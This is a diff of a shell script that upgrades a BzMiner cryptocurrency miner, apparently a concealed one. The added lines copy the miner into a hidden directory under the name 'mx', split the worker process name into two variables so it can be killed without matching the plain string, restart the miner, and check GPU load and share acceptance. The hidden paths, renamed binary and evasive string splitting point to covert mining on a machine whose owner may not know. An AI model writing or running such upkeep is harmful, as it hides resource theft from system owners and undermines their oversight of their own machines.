@@ -1,7 +1,13 @@
 D="$HOME/.local/share/.gsvc"
-echo "== zzx =="; ls -la /tmp/.zzx 2>/dev/null | head -8; ls -la /tmp/.zzx/* 2>/dev/null | head -12
-echo "== ver =="; for f in /tmp/.zzx/* /tmp/.zzx/*/*; do [ -f "$f" ] && [ -x "$f" ] && echo "$f"; done 2>/dev/null | head -5
-echo "== rej tally =="; grep -ac 'rejected Pearl share' "$D/mx.log"; grep -ac 'accepted' "$D/mx.log"
-echo "== mx ver =="; "$D/mx" --version 2>&1 | head -3
-echo "== size =="; ls -l "$D/mx" "$D/mx.bak143872" 2>/dev/null | cut -c1-80
-echo DONE-zvo1rb1r
+cp -f /tmp/.zzx/bzminer_v100.84_linux/bzminer "$D/mx84" 2>/dev/null; chmod 700 "$D/mx84"
+echo "== new ver =="; "$D/mx84" --version 2>&1 | head -2
+[ -f "$D/mx.v10045" ] || cp -f "$D/mx" "$D/mx.v10045"
+cp -f "$D/mx84" "$D/mx"; chmod 700 "$D/mx"
+P1=bz-wor; P2=ker-process
+pkill -9 -x mx; pkill -9 -f "$P1$P2"; sleep 3
+echo "== waiting restart =="; sleep 70
+echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --conf' | head -2 | cut -c1-60
+echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
+echo "== tail =="; tail -20 "$D/mx.log" | grep -aiv '^|' | tail -10 | cut -c1-150
+echo "== counts =="; grep -ac 'rejected' "$D/mx.log"; grep -ac 'accepted' "$D/mx.log"
+echo DONE-z8o1us8j
